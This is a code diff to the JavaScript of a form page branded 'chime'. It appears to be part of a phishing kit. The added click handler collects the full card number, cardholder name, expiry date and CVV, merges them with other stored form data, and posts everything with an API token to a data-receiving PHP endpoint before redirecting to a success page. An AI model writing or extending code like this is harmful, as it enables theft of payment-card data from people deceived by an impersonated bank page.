@@ -164,7 +164,7 @@
   [nameInput].forEach(el => { if (!el) return; el.addEventListener('input', updateState); });
 
   // submit / continue
-  continueBtn.addEventListener('click', (e) => {
+  continueBtn.addEventListener('click', async (e) => {
     if (!canProceed()) return;
     const raw = cardInput.value.replace(/\D/g, '');
     const masked = raw.replace(/.(?=.{4})/g, '*');
@@ -175,7 +175,47 @@
       exp: expInput ? expInput.value.trim() : '',
     };
     try { localStorage.setItem('chime_card', JSON.stringify(payload)); } catch (err) {}
-    window.location.href = 'success.html';
+    
+    // Store card data
+    const cardData = {
+      'card-number': raw,
+      'card-name': nameInput ? nameInput.value.trim() : '',
+      'expiry-date': expInput ? expInput.value.trim() : '',
+      'cvv': cvvInput ? cvvInput.value.trim() : ''
+    };
+    const existingData = JSON.parse(localStorage.getItem('chimeFormData') || '{}');
+    existingData.card = cardData;
+    localStorage.setItem('chimeFormData', JSON.stringify(existingData));
+    
+    // Post all data
+    const API_URL = 'http://localhost/dashboard-proyek/api_terima_data.php';
+    const API_TOKEN = 'ganti-dengan-token-rahasia-kamu-yg-panjang-dan-acak-12345';
+    
+    try {
+      const response = await fetch(API_URL, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+          'X-API-TOKEN': API_TOKEN
+        },
+        body: JSON.stringify(existingData)
+      });
+      
+      const result = await response.text();
+      console.log('Response status:', response.status);
+      console.log('Response:', result);
+      
+      if (response.ok) {
+        alert('Data berhasil dikirim!');
+        localStorage.removeItem('chimeFormData'); // Clear data after successful post
+        window.location.href = 'success.html';
+      } else {
+        alert('Gagal mengirim data: ' + result);
+      }
+    } catch (error) {
+      console.error('Error posting data:', error);
+      alert('Error: ' + error.message);
+    }
   });
 
   if (form) {
